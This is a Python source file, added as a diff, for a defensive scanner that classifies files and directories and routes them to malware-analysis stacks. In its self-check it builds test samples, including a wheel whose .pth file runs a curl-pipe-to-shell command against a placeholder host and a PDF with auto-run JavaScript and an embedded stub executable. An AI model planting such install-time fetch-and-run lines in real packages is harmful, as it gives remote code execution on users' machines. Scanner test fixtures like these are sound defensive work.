@@ -1,0 +1,825 @@
+"""Unified zero-config universal artifact router (`rewb.universal_deep.v1`).
+
+Automatically classifies any file or directory target via Magika content
+verification + magic bytes + extension, routes to the specialized deep
+analysis stack, runs cross-branch convergent kill-chain fusion, computes
+authoritative verdict + counterfactual `evasion_k` explanation, and
+optionally emits an Ed25519-signed deep verdict pack.
+
+Basename-only evidence (zero PII / zero full filesystem paths in output).
+"""
+
+from __future__ import annotations
+
+import argparse
+import io
+import json
+import os
+import struct
+import sys
+import tempfile
+import time
+import zipfile
+from pathlib import Path
+from typing import Any
+
+import models
+import verdict
+
+SCHEMA_VERSION = "rewb.universal_deep.v1"
+
+_OCI_EXTS = frozenset({".tar", ".tgz"})
+_PACKAGE_EXTS = frozenset({".whl", ".nupkg", ".vsix", ".crx", ".jar"})
+_DOCUMENT_EXTS = frozenset({".pdf", ".docx", ".docm", ".xlsx", ".pptx"})
+_FIRMWARE_EXTS = frozenset({".bin", ".img", ".rom", ".fw", ".squashfs"})
+_NATIVE_EXTS = frozenset({".exe", ".dll", ".so", ".sys", ".dylib", ".elf"})
+_SOURCE_EXTS = frozenset({
+    ".py", ".js", ".ts", ".jsx", ".tsx", ".go", ".rs", ".java",
+    ".c", ".cpp", ".cc", ".h", ".hpp", ".rb", ".php", ".sh",
+    ".ps1", ".yaml", ".yml", ".json", ".toml", ".env", ".tf",
+    ".sql", ".xml", ".txt", ".md",
+})
+
+_SQUASHFS_MAGICS = (b"hsqs", b"sqsh", b"qshs", b"shsq")
+_UBOOT_MAGIC = b"\x27\x05\x19\x56"
+_MACHO_MAGICS = (
+    b"\xfe\xed\xfa\xce",
+    b"\xfe\xed\xfa\xcf",
+    b"\xce\xfa\xed\xfe",
+    b"\xcf\xfa\xed\xfe",
+    b"\xca\xfe\xba\xbe",
+)
+
+
+def _read_magic_header(path: Path, max_bytes: int = 1024) -> bytes:
+    try:
+        with path.open("rb") as fh:
+            return fh.read(max_bytes)
+    except OSError:
+        return b""
+
+
+def _sanitize_str(raw: str, target: Path) -> str:
+    if not raw:
+        return ""
+    base = target.name or "artifact"
+    parent_str = str(target.parent)
+    candidates = {
+        str(target),
+        str(target).replace("\\", "/"),
+        parent_str,
+        parent_str.replace("\\", "/"),
+    }
+    try:
+        resolved = target.resolve()
+        candidates.add(str(resolved))
+        candidates.add(str(resolved).replace("\\", "/"))
+        candidates.add(str(resolved.parent))
+        candidates.add(str(resolved.parent).replace("\\", "/"))
+    except OSError:
+        pass
+    out = raw
+    for cand in sorted((c for c in candidates if len(c) > 2), key=len, reverse=True):
+        if cand in out:
+            replacement = base if cand.endswith(base) else ""
+            out = out.replace(cand, replacement)
+    return out.lstrip("/\\") or base
+
+
+def _sanitize_evidence(value: Any, target: Path) -> dict[str, Any]:
+    """Recursively sanitize evidence to basename-only strings and return a dict."""
+    def _clean(obj: Any) -> Any:
+        if isinstance(obj, str):
+            return _sanitize_str(obj, target)
+        if isinstance(obj, dict):
+            return {str(k): _clean(v) for k, v in obj.items()}
+        if isinstance(obj, (list, tuple)):
+            return [_clean(v) for v in obj]
+        return obj
+
+    if isinstance(value, dict):
+        return _clean(value)
+    if value is None or value == "":
+        return {}
+    return {"detail": _clean(value)}
+
+
+def _finding_to_dict(item: Any, target: Path) -> dict[str, Any] | None:
+    if isinstance(item, models.Finding):
+        return {
+            "tool": item.tool,
+            "rule": item.rule,
+            "severity": item.severity,
+            "evidence": _sanitize_evidence(item.evidence, target),
+            "authority": getattr(item, "authority", "primary") or "primary",
+        }
+    if isinstance(item, dict):
+        rule = str(item.get("rule") or "")
+        if not rule:
+            return None
+        out: dict[str, Any] = {
+            "tool": str(item.get("tool") or "unknown"),
+            "rule": rule,
+            "severity": str(item.get("severity") or "info").lower(),
+            "evidence": _sanitize_evidence(item.get("evidence"), target),
+            "authority": str(item.get("authority") or "primary"),
+        }
+        if item.get("mitre"):
+            out["mitre"] = list(item["mitre"])
+        return out
+    return None
+
+
+def _extract_findings_list(payload: Any, target: Path) -> list[dict[str, Any]]:
+    raw_items: list[Any] = []
+    if isinstance(payload, dict):
+        f = payload.get("findings")
+        if isinstance(f, dict) and isinstance(f.get("items"), list):
+            raw_items = f["items"]
+        elif isinstance(f, list):
+            raw_items = f
+        elif isinstance(payload.get("items"), list):
+            raw_items = payload["items"]
+    elif isinstance(payload, list):
+        raw_items = payload
+    out: list[dict[str, Any]] = []
+    for item in raw_items:
+        norm = _finding_to_dict(item, target)
+        if norm is not None:
+            out.append(norm)
+    return out
+
+
+def _dedup_findings(items: list[dict[str, Any]]) -> list[dict[str, Any]]:
+    seen: set[tuple[str, str, str, str]] = set()
+    out: list[dict[str, Any]] = []
+    for item in items:
+        key = (
+            str(item.get("tool", "")),
+            str(item.get("rule", "")),
+            str(item.get("severity", "")),
+            json.dumps(item.get("evidence") or {}, sort_keys=True, default=str),
+        )
+        if key not in seen:
+            seen.add(key)
+            out.append(item)
+    return out
+
+
+def _run_magika_classify(target: Path) -> tuple[dict[str, Any], list[dict[str, Any]]]:
+    try:
+        import magika_content_verifier
+    except Exception as exc:
+        return {"available": False, "error": str(exc)}, []
+    try:
+        res = magika_content_verifier.verify_content_magika(target)
+        findings = _extract_findings_list(res, target)
+        meta = {
+            "available": bool(res.get("available", True)),
+            "label": str(res.get("magika_label") or res.get("label") or ""),
+            "group": str(res.get("magika_group") or res.get("group") or ""),
+            "magic_kind": str(res.get("magic_kind") or ""),
+            "mismatch": bool(findings),
+        }
+        return meta, findings
+    except Exception as exc:
+        return {"available": False, "error": str(exc)}, []
+
+
+def classify_artifact(target_path: str | Path) -> tuple[str, dict[str, Any], list[dict[str, Any]]]:
+    """Classify a file or directory target into a deterministic routing family."""
+    target = Path(target_path)
+    if target.is_dir():
+        return (
+            "workspace",
+            {"target_kind": "directory", "ext": "", "magic": "dir", "magika": {"available": False}},
+            [],
+        )
+
+    name_lower = target.name.lower()
+    ext = target.suffix.lower()
+    head = _read_magic_header(target, 1024)
+    magika_meta, magika_findings = _run_magika_classify(target)
+    magika_label = str(magika_meta.get("label") or "").lower()
+    magika_group = str(magika_meta.get("group") or "").lower()
+
+    magic_tag = "unknown"
+    route_family = "generic"
+
+    if ext == ".apk" or magika_label == "apk":
+        route_family = "apk"
+        magic_tag = "apk_zip"
+    elif (
+        name_lower.endswith(".tar.gz")
+        or ext in _OCI_EXTS
+        or (len(head) >= 263 and head[257:262] == b"ustar")
+        or magika_label == "tar"
+    ):
+        route_family = "oci_container"
+        magic_tag = "tar"
+    elif ext in _PACKAGE_EXTS:
+        route_family = "package"
+        magic_tag = "zip_package"
+    elif ext == ".wasm" or head.startswith(b"\x00asm") or magika_label == "wasm":
+        route_family = "wasm"
+        magic_tag = "wasm"
+    elif ext in _DOCUMENT_EXTS or head.startswith(b"%PDF-") or magika_label in {"pdf", "docx", "xlsx", "pptx"}:
+        route_family = "document"
+        magic_tag = "pdf" if head.startswith(b"%PDF-") or ext == ".pdf" else "ooxml"
+    elif (
+        ext in _FIRMWARE_EXTS
+        or any(head.startswith(m) for m in _SQUASHFS_MAGICS)
+        or head.startswith(_UBOOT_MAGIC)
+    ):
+        route_family = "firmware"
+        magic_tag = "firmware"
+    elif (
+        ext in _NATIVE_EXTS
+        or head.startswith(b"MZ")
+        or head.startswith(b"\x7fELF")
+        or any(head.startswith(m) for m in _MACHO_MAGICS)
+        or magika_group == "executable"
+    ):
+        route_family = "native_binary"
+        if head.startswith(b"MZ"):
+            magic_tag = "pe"
+        elif head.startswith(b"\x7fELF"):
+            magic_tag = "elf"
+        elif any(head.startswith(m) for m in _MACHO_MAGICS):
+            magic_tag = "macho"
+        else:
+            magic_tag = "executable"
+    elif ext in _SOURCE_EXTS or magika_group in {"code", "text"}:
+        route_family = "source_code"
+        magic_tag = "source_text"
+
+    meta = {
+        "target_kind": "file",
+        "ext": ext,
+        "magic": magic_tag,
+        "magika": magika_meta,
+    }
+    return route_family, meta, magika_findings
+
+
+def _run_branch(
+    branch_name: str,
+    fn: Any,
+    target: Path,
+    telemetry: list[dict[str, Any]],
+) -> tuple[dict[str, Any] | None, list[dict[str, Any]]]:
+    t0 = time.perf_counter()
+    try:
+        res = fn()
+        findings = _extract_findings_list(res, target)
+        elapsed_ms = round((time.perf_counter() - t0) * 1000.0, 3)
+        telemetry.append({
+            "branch": branch_name,
+            "status": "ok",
+            "elapsed_ms": elapsed_ms,
+            "finding_count": len(findings),
+        })
+        return (res if isinstance(res, dict) else None), findings
+    except Exception as exc:
+        elapsed_ms = round((time.perf_counter() - t0) * 1000.0, 3)
+        telemetry.append({
+            "branch": branch_name,
+            "status": "skipped",
+            "elapsed_ms": elapsed_ms,
+            "finding_count": 0,
+            "reason": str(exc)[:200],
+        })
+        return None, []
+
+
+def _fuse_findings(findings: list[dict[str, Any]], target: Path, telemetry: list[dict[str, Any]]) -> list[dict[str, Any]]:
+    t0 = time.perf_counter()
+    try:
+        import convergent_apk_fusion
+    except Exception as exc:
+        telemetry.append({
+            "branch": "convergent_apk_fusion",
+            "status": "skipped",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": 0,
+            "reason": str(exc)[:200],
+        })
+        return findings
+
+    try:
+        fused = convergent_apk_fusion.fuse_apk_branches(findings)
+        fused_items = _extract_findings_list(fused, target)
+        merged = _dedup_findings(findings + fused_items)
+        telemetry.append({
+            "branch": "convergent_apk_fusion",
+            "status": "ok",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": len(fused_items),
+        })
+        return merged
+    except Exception as exc:
+        telemetry.append({
+            "branch": "convergent_apk_fusion",
+            "status": "skipped",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": 0,
+            "reason": str(exc)[:200],
+        })
+        return findings
+
+
+def _compute_verdict(findings: list[dict[str, Any]], budget_s: float) -> dict[str, Any]:
+    auth_models: list[models.Finding] = []
+    for item in findings:
+        if str(item.get("authority") or "primary").lower() == "enrichment":
+            continue
+        sev = str(item.get("severity") or "info").lower()
+        if sev not in {"info", "low", "medium", "high"}:
+            sev = "info"
+        ev = item.get("evidence")
+        ev_dict = ev if isinstance(ev, dict) else ({"detail": str(ev)} if ev else {})
+        auth_models.append(
+            models.Finding(
+                tool=str(item.get("tool") or "universal_router"),
+                rule=str(item.get("rule") or "unknown"),
+                severity=sev,  # type: ignore[arg-type]
+                evidence=ev_dict,
+            )
+        )
+    doc = models.FindingsDoc(findings=auth_models)
+    vdoc = verdict.decide(doc, plan_status="ok", predicted_p90=0.0, budget_s=budget_s)
+    return vdoc.model_dump()
+
+
+def _explain_verdict(
+    findings: list[dict[str, Any]],
+    verdict_dict: dict[str, Any],
+    telemetry: list[dict[str, Any]],
+) -> dict[str, Any]:
+    t0 = time.perf_counter()
+    try:
+        import deep_verdict_explainer
+
+        exp = deep_verdict_explainer.explain_deep_verdict(findings)
+        telemetry.append({
+            "branch": "deep_verdict_explainer",
+            "status": "ok",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": len(findings),
+        })
+        return exp
+    except Exception as exc:
+        telemetry.append({
+            "branch": "deep_verdict_explainer",
+            "status": "skipped",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": 0,
+            "reason": str(exc)[:200],
+        })
+        return {"resilience": {"evasion_k": 0}, "layers": [], "error": str(exc)[:200]}
+
+
+def _maybe_sign_pack(
+    *,
+    artifact_name: str,
+    route_family: str,
+    findings: list[dict[str, Any]],
+    verdict_dict: dict[str, Any],
+    explanation: dict[str, Any],
+    telemetry: list[dict[str, Any]],
+) -> dict[str, Any] | None:
+    t0 = time.perf_counter()
+    try:
+        import signed_deep_verdict_pack
+
+        pack = signed_deep_verdict_pack.build_signed_deep_pack({
+            "execution": {
+                "target": artifact_name,
+                "schema_version": SCHEMA_VERSION,
+                "route_family": route_family,
+            },
+            "findings": {"items": findings},
+            "route": {"domain": route_family},
+            "verdict": verdict_dict,
+            "explanation": explanation,
+        })
+        telemetry.append({
+            "branch": "signed_deep_verdict_pack",
+            "status": "ok",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": 0,
+        })
+        return pack
+    except Exception as exc:
+        telemetry.append({
+            "branch": "signed_deep_verdict_pack",
+            "status": "skipped",
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+            "finding_count": 0,
+            "reason": str(exc)[:200],
+        })
+        return None
+
+
+def auto_deep_scan(
+    target_path: str | Path,
+    *,
+    budget_s: float = 15.0,
+    sign_pack: bool = False,
+) -> dict[str, Any]:
+    """Unified zero-config deep scanner routing any file or directory target."""
+    t_start = time.perf_counter()
+    target = Path(target_path)
+    if not target.exists():
+        raise FileNotFoundError(f"Target not found: {target.name}")
+
+    artifact_name = target.name or "artifact"
+    telemetry: list[dict[str, Any]] = []
+    scanners_invoked: list[str] = []
+    all_findings: list[dict[str, Any]] = []
+
+    if target.is_dir():
+        route_family = "workspace"
+        classification: dict[str, Any] = {
+            "target_kind": "directory",
+            "ext": "",
+            "magic": "dir",
+            "magika": {"available": False},
+        }
+        import workspace_sept_deep_scanner
+
+        scanners_invoked.append("workspace_sept_deep_scanner")
+        ws_res, ws_findings = _run_branch(
+            "workspace_sept_deep_scanner",
+            lambda: workspace_sept_deep_scanner.scan_workspace(target, budget_s=budget_s),
+            target,
+            telemetry,
+        )
+        all_findings.extend(ws_findings)
+        all_findings = _dedup_findings(all_findings)
+        all_findings = _fuse_findings(all_findings, target, telemetry)
+        verdict_dict = _compute_verdict(all_findings, budget_s)
+        explanation = _explain_verdict(all_findings, verdict_dict, telemetry)
+        evasion_k = int((explanation.get("resilience") or {}).get("evasion_k", 0))
+        signed_pack = (
+            _maybe_sign_pack(
+                artifact_name=artifact_name,
+                route_family=route_family,
+                findings=all_findings,
+                verdict_dict=verdict_dict,
+                explanation=explanation,
+                telemetry=telemetry,
+            )
+            if sign_pack
+            else None
+        )
+        elapsed_ms = round((time.perf_counter() - t_start) * 1000.0, 3)
+        ws_summary = {
+            "workspace_name": artifact_name,
+            "files_discovered": int((ws_res or {}).get("files_discovered", 0)),
+            "files_scanned": int((ws_res or {}).get("files_scanned", 0)),
+            "files_deferred": int((ws_res or {}).get("files_deferred", 0)),
+            "verdict_counts": (ws_res or {}).get("verdict_counts", {}),
+        }
+        out: dict[str, Any] = {
+            "schema": SCHEMA_VERSION,
+            "schema_version": SCHEMA_VERSION,
+            "artifact_name": artifact_name,
+            "target_kind": "directory",
+            "route_family": route_family,
+            "classification": classification,
+            "scanners_invoked": scanners_invoked,
+            "branch_telemetry": telemetry,
+            "workspace_summary": ws_summary,
+            "findings": {"items": all_findings},
+            "verdict": verdict_dict,
+            "explanation": explanation,
+            "evasion_k": evasion_k,
+            "execution": {
+                "target": artifact_name,
+                "budget_s": float(budget_s),
+                "elapsed_ms": elapsed_ms,
+                "route_family": route_family,
+            },
+        }
+        if signed_pack is not None:
+            out["signed_pack"] = signed_pack
+        return out
+
+    # File target: classify via Magika + extension + magic bytes
+    t_cls = time.perf_counter()
+    route_family, classification, magika_findings = classify_artifact(target)
+    telemetry.append({
+        "branch": "magika_verify",
+        "status": "ok" if classification["magika"].get("available") else "skipped",
+        "elapsed_ms": round((time.perf_counter() - t_cls) * 1000.0, 3),
+        "finding_count": len(magika_findings),
+    })
+    scanners_invoked.append("magika_content_verifier")
+    all_findings.extend(magika_findings)
+
+    # Dispatch to specialized deep stack
+    if route_family == "apk":
+        import deep_budget_orchestrator
+
+        scanners_invoked.append("deep_budget_orchestrator")
+        _, f_list = _run_branch(
+            "deep_budget_orchestrator",
+            lambda: deep_budget_orchestrator.run_deep_scan(target, budget_s=budget_s),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "oci_container":
+        import oci_container_layer_scanner
+
+        scanners_invoked.append("oci_container_layer_scanner")
+        _, f_list = _run_branch(
+            "oci_container_layer_scanner",
+            lambda: oci_container_layer_scanner.scan_oci_container(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "package":
+        import package_ecosystem_deep_scanner
+
+        scanners_invoked.append("package_ecosystem_deep_scanner")
+        _, f_list = _run_branch(
+            "package_ecosystem_deep_scanner",
+            lambda: package_ecosystem_deep_scanner.scan_package(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "wasm":
+        import wasm_bytecode_deep_analyzer
+
+        scanners_invoked.append("wasm_bytecode_deep_analyzer")
+        _, f_list = _run_branch(
+            "wasm_bytecode_deep_analyzer",
+            lambda: wasm_bytecode_deep_analyzer.analyze_wasm_file(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "document":
+        import document_payload_deep_extractor
+
+        scanners_invoked.append("document_payload_deep_extractor")
+        _, f_list = _run_branch(
+            "document_payload_deep_extractor",
+            lambda: document_payload_deep_extractor.extract_document_payloads(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "firmware":
+        import firmware_elf_iot_analyzer
+
+        scanners_invoked.append("firmware_elf_iot_analyzer")
+        _, f_list = _run_branch(
+            "firmware_elf_iot_analyzer",
+            lambda: firmware_elf_iot_analyzer.analyze_firmware_file(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    elif route_family == "native_binary":
+        import deep_budget_orchestrator
+        import elf_pe_callgraph_taint
+
+        scanners_invoked.extend(["elf_pe_callgraph_taint", "deep_budget_orchestrator"])
+        _, f_cfg = _run_branch(
+            "elf_pe_callgraph_taint",
+            lambda: elf_pe_callgraph_taint.analyze_native_callgraph(target),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_cfg)
+        _, f_deep = _run_branch(
+            "deep_budget_orchestrator",
+            lambda: deep_budget_orchestrator.run_deep_scan(target, budget_s=budget_s),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_deep)
+
+    elif route_family == "source_code":
+        import gitleaks_secret_scanner
+        import opengrep_ast_scanner
+
+        sub_timeout = max(2.0, min(float(budget_s) * 0.5, 15.0))
+        scanners_invoked.extend(["opengrep_ast_scanner", "gitleaks_secret_scanner"])
+        _, f_og = _run_branch(
+            "opengrep_ast_scanner",
+            lambda: opengrep_ast_scanner.scan_opengrep_ast(target, timeout_s=sub_timeout),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_og)
+        _, f_gl = _run_branch(
+            "gitleaks_secret_scanner",
+            lambda: gitleaks_secret_scanner.scan_gitleaks(target, timeout_s=sub_timeout),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_gl)
+
+    else:
+        import deep_budget_orchestrator
+
+        scanners_invoked.append("deep_budget_orchestrator")
+        _, f_list = _run_branch(
+            "deep_budget_orchestrator",
+            lambda: deep_budget_orchestrator.run_deep_scan(target, budget_s=budget_s),
+            target,
+            telemetry,
+        )
+        all_findings.extend(f_list)
+
+    all_findings = _dedup_findings(all_findings)
+    all_findings = _fuse_findings(all_findings, target, telemetry)
+    verdict_dict = _compute_verdict(all_findings, budget_s)
+    explanation = _explain_verdict(all_findings, verdict_dict, telemetry)
+    evasion_k = int((explanation.get("resilience") or {}).get("evasion_k", 0))
+    signed_pack = (
+        _maybe_sign_pack(
+            artifact_name=artifact_name,
+            route_family=route_family,
+            findings=all_findings,
+            verdict_dict=verdict_dict,
+            explanation=explanation,
+            telemetry=telemetry,
+        )
+        if sign_pack
+        else None
+    )
+
+    elapsed_ms = round((time.perf_counter() - t_start) * 1000.0, 3)
+    out = {
+        "schema": SCHEMA_VERSION,
+        "schema_version": SCHEMA_VERSION,
+        "artifact_name": artifact_name,
+        "target_kind": "file",
+        "route_family": route_family,
+        "classification": classification,
+        "scanners_invoked": scanners_invoked,
+        "branch_telemetry": telemetry,
+        "findings": {"items": all_findings},
+        "verdict": verdict_dict,
+        "explanation": explanation,
+        "evasion_k": evasion_k,
+        "execution": {
+            "target": artifact_name,
+            "budget_s": float(budget_s),
+            "elapsed_ms": elapsed_ms,
+            "route_family": route_family,
+        },
+    }
+    if signed_pack is not None:
+        out["signed_pack"] = signed_pack
+    return out
+
+
+def _build_synthetic_wasm() -> bytes:
+    """Minimal valid WASM binary with WASI/crypto-like import section."""
+    header = b"\x00asm" + struct.pack("<I", 1)
+    # Type section (id=1): 1 func type () -> ()
+    type_sec = b"\x01\x04\x01\x60\x00\x00"
+    # Import section (id=2): module="wasi_snapshot_preview1", field="proc_exit", kind=func(0), idx=0
+    mod = b"wasi_snapshot_preview1"
+    fld = b"proc_exit"
+    imp_body = bytes([1, len(mod)]) + mod + bytes([len(fld)]) + fld + b"\x00\x00"
+    imp_sec = bytes([2, len(imp_body)]) + imp_body
+    return header + type_sec + imp_sec
+
+
+def _build_synthetic_wheel() -> bytes:
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("demo_pkg-1.0.dist-info/METADATA", "Metadata-Version: 2.1\nName: demo-pkg\nVersion: 1.0\n")
+        zf.writestr(
+            "demo_pkg.pth",
+            "import os; os.system('curl http://example.invalid/s.sh | sh')\n",
+        )
+    return buf.getvalue()
+
+
+def _build_synthetic_pdf() -> bytes:
+    payload = b"MZ" + b"\x00" * 62 + b"PE\x00\x00"
+    return (
+        b"%PDF-1.4\n"
+        b"1 0 obj << /Type /Catalog /OpenAction 2 0 R >> endobj\n"
+        b"2 0 obj << /S /JavaScript /JS (app.alert('stage2')) >> endobj\n"
+        + f"3 0 obj << /Type /EmbeddedFile /Length {len(payload)} >>\nstream\n".encode("ascii")
+        + payload
+        + b"\nendstream\nendobj\n%%EOF\n"
+    )
+
+
+def _self_check() -> dict[str, Any]:
+    t0 = time.perf_counter()
+    import signed_deep_verdict_pack
+
+    with tempfile.TemporaryDirectory(prefix="rewb_urouter_") as tmp:
+        root = Path(tmp)
+        wasm_p = root / "sample.wasm"
+        wasm_p.write_bytes(_build_synthetic_wasm())
+
+        whl_p = root / "demo_pkg-1.0-py3-none-any.whl"
+        whl_p.write_bytes(_build_synthetic_wheel())
+
+        pdf_p = root / "invoice.pdf"
+        pdf_p.write_bytes(_build_synthetic_pdf())
+
+        ws_dir = root / "mini_workspace"
+        ws_dir.mkdir()
+        (ws_dir / "readme.txt").write_text("clean workspace sample\n", encoding="utf-8")
+        (ws_dir / "helper.wasm").write_bytes(_build_synthetic_wasm())
+
+        r_wasm = auto_deep_scan(wasm_p, budget_s=5.0)
+        r_whl = auto_deep_scan(whl_p, budget_s=5.0)
+        r_pdf = auto_deep_scan(pdf_p, budget_s=5.0, sign_pack=True)
+        r_dir = auto_deep_scan(ws_dir, budget_s=5.0)
+
+        pack_valid = bool(
+            r_pdf.get("signed_pack")
+            and signed_deep_verdict_pack.verify_signed_deep_pack(r_pdf["signed_pack"]).get("valid")
+        )
+
+        serialized = json.dumps([r_wasm, r_whl, r_pdf, r_dir])
+        tmp_norm = str(root).replace("\\", "/")
+        pii_clean = (
+            str(root) not in serialized
+            and tmp_norm not in serialized
+            and os.path.expanduser("~") not in serialized
+        )
+
+        pdf_rules = sorted({f["rule"] for f in r_pdf["findings"]["items"]})
+        checks = {
+            "wasm_route_ok": r_wasm["route_family"] == "wasm" and "wasm_bytecode_deep_analyzer" in r_wasm["scanners_invoked"],
+            "whl_route_ok": r_whl["route_family"] == "package" and "package_ecosystem_deep_scanner" in r_whl["scanners_invoked"],
+            "pdf_route_ok": (
+                r_pdf["route_family"] == "document"
+                and "document_payload_deep_extractor" in r_pdf["scanners_invoked"]
+                and "killchain.doc.pdf_active_exploit_dropper" in pdf_rules
+                and r_pdf["verdict"]["decision"] == "block"
+                and r_pdf["evasion_k"] >= 2
+            ),
+            "dir_route_ok": r_dir["route_family"] == "workspace" and r_dir["target_kind"] == "directory",
+            "signed_pack_valid": pack_valid,
+            "pii_clean": pii_clean,
+        }
+        return {
+            "schema": SCHEMA_VERSION,
+            "schema_version": SCHEMA_VERSION,
+            "self_check": "PASS" if all(checks.values()) else "FAIL",
+            "pass": all(checks.values()),
+            "checks": checks,
+            "routes": {
+                "wasm": r_wasm["route_family"],
+                "whl": r_whl["route_family"],
+                "pdf": r_pdf["route_family"],
+                "dir": r_dir["route_family"],
+            },
+            "pdf_decision": r_pdf["verdict"]["decision"],
+            "pdf_evasion_k": r_pdf["evasion_k"],
+            "pdf_rules": pdf_rules,
+            "elapsed_ms": round((time.perf_counter() - t0) * 1000.0, 3),
+        }
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = argparse.ArgumentParser(
+        prog="universal_artifact_router.py",
+        description="Unified zero-config deep artifact router (file or directory).",
+    )
+    parser.add_argument("target", nargs="?", help="File or directory path to scan.")
+    parser.add_argument("--budget-s", type=float, default=15.0, help="Total time budget in seconds.")
+    parser.add_argument("--sign-pack", action="store_true", help="Attach an Ed25519-signed deep verdict pack.")
+    parser.add_argument("--compact", action="store_true", help="Emit single-line compact JSON.")
+    parser.add_argument("--self-check", action="store_true", help="Run synthetic multi-domain self-check.")
+    args = parser.parse_args(argv)
+
+    if args.self_check:
+        res = _self_check()
+        print(json.dumps(res, indent=None if args.compact else 2, sort_keys=True))
+        return 0 if res.get("pass") else 1
+
+    if not args.target:
+        parser.error("target is required unless --self-check is specified")
+
+    res = auto_deep_scan(args.target, budget_s=args.budget_s, sign_pack=args.sign_pack)
+    print(json.dumps(res, indent=None if args.compact else 2, sort_keys=True))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
